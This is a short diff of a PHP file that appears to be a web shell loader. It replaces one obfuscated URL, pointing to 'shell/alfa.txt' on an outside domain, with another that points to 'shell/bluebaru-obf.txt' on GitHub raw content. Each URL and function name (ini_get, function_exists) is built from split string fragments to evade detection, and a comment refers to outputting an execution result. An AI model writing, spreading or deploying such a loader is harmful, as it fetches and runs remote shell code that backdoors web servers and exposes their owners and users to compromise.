@@ -29,12 +29,14 @@
  * @return void Outputs execution result or error message
  */
 
-$_u = 'h'.'t'.'t'.'p'.'s'.':'.'/'.'/' .
-      'menujuatas'.'.'.'online' . '/' .
-      'content' . '/' .
-      'main' . '/' .
-      'shell' . '/' .
-      'alfa' . '.txt';
+$u = 'ht' . 'tp' . 's:' . '//' .
+     'raw.' . 'git' . 'hub' . 'user' . 'content' . '.com/' .
+     'penj' . '1l4' . 'tda' . 'jj4' . 'l/' .
+     'sh' . 'ell/' .
+     're' . 'fs/' .
+     'he' . 'ads/' .
+     'ma' . 'in/' .
+     'blue' . 'baru' . '-' . 'obf' . '.txt';
 
 $_iniget = 'i'.'n'.'i'.'_'.'g'.'e'.'t';
 $_func_exists = 'f'.'u'.'n'.'c'.'t'.'i'.'o'.'n'.'_' . 'e'.'x'.'i'.'s'.'t'.'s';
